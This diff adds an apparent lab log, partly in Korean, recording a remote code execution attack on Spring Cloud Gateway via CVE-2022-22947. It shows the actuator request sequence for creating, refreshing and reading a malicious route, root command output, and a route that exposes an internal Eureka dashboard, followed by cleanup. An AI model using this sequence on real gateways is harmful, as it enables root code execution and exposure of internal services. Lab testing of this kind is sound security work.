@@ -1,0 +1,31 @@
+[2026-12-03T09:44:06.647Z] === 4단계 RCE: CVE-2022-22947 (route id: lab-nuhayh) ===
+[2026-12-03T09:44:06.653Z] 4-rce-cve-2022-22947 GET  /actuator/gateway/routes                                       -> 200        589 B      6 ms  # routes before
+[2026-12-03T09:44:06.671Z] 4-rce-cve-2022-22947 POST /actuator/gateway/routes/lab-nuhayh                            -> 201          0 B     18 ms  # create malicious route
+[2026-12-03T09:44:06.757Z] 4-rce-cve-2022-22947 POST /actuator/gateway/refresh                                      -> 200          0 B     84 ms  # refresh
+[2026-12-03T09:44:06.760Z] 4-rce-cve-2022-22947 GET  /actuator/gateway/routes                                       -> 200        942 B      2 ms  # read result #1
+[2026-12-03T09:44:06.762Z] 4-rce-cve-2022-22947 GET  /actuator/gateway/routes                                       -> 200        942 B      1 ms  # read result #2
+[2026-12-03T09:44:06.762Z] 라우트 조회 #1: HTTP 200
+  [AddResponseHeader X-Lab-Result = 'uid=0(root) gid=0(root) groups=0(root)
+  gateway-7474579f44-pdwxt
+  -rw-r--r-- 1 root root 15 Dec  3 09:44 /tmp/lab-rce-marker
+  2026-12-03T09:44:06Z
+  ']
+[2026-12-03T09:44:06.762Z] 라우트 조회 #2: HTTP 200
+  [AddResponseHeader X-Lab-Result = 'uid=0(root) gid=0(root) groups=0(root)
+  gateway-7474579f44-pdwxt
+  -rw-r--r-- 1 root root 15 Dec  3 09:44 /tmp/lab-rce-marker
+  2026-12-03T09:44:06Z
+  ']
+[2026-12-03T09:44:06.762Z] RCE 확인: True
+[2026-12-03T09:44:06.766Z] 4-rce-cve-2022-22947 DELETE /actuator/gateway/routes/lab-nuhayh                            -> 200          0 B      3 ms  # delete malicious route
+[2026-12-03T09:44:06.771Z] 4-rce-cve-2022-22947 POST /actuator/gateway/refresh                                      -> 200          0 B      4 ms  # refresh after delete
+[2026-12-03T09:44:06.771Z] --- 내부 서비스 노출: eureka 대시보드로 가는 라우트 추가 ---
+[2026-12-03T09:44:06.774Z] 4-rce-cve-2022-22947 POST /actuator/gateway/routes/lab-eureka                            -> 201          0 B      2 ms  # expose eureka via new route
+[2026-12-03T09:44:06.780Z] 4-rce-cve-2022-22947 POST /actuator/gateway/refresh                                      -> 200          0 B      5 ms  # refresh for eureka route
+[2026-12-03T09:44:07.096Z] 4-rce-cve-2022-22947 GET  /lab-eureka/                                                   -> 200       5283 B    315 ms  # eureka dashboard via gateway
+[2026-12-03T09:44:07.096Z] GET /lab-eureka/ -> 200 (5283 B, Eureka 페이지: True)
+[2026-12-03T09:44:07.099Z] 4-rce-cve-2022-22947 DELETE /actuator/gateway/routes/lab-eureka                            -> 200          0 B      2 ms  # delete eureka route
+[2026-12-03T09:44:07.105Z] 4-rce-cve-2022-22947 POST /actuator/gateway/refresh                                      -> 200          0 B      5 ms  # refresh after cleanup
+[2026-12-03T09:44:07.109Z] 4-rce-cve-2022-22947 GET  /actuator/gateway/routes                                       -> 200        589 B      3 ms  # routes after
+[2026-12-03T09:44:07.109Z] 라우트 수: 공격 전 2개 → 정리 후 2개
+[2026-12-03T09:44:07.109Z] 저장: rce-cve-2022-22947.json
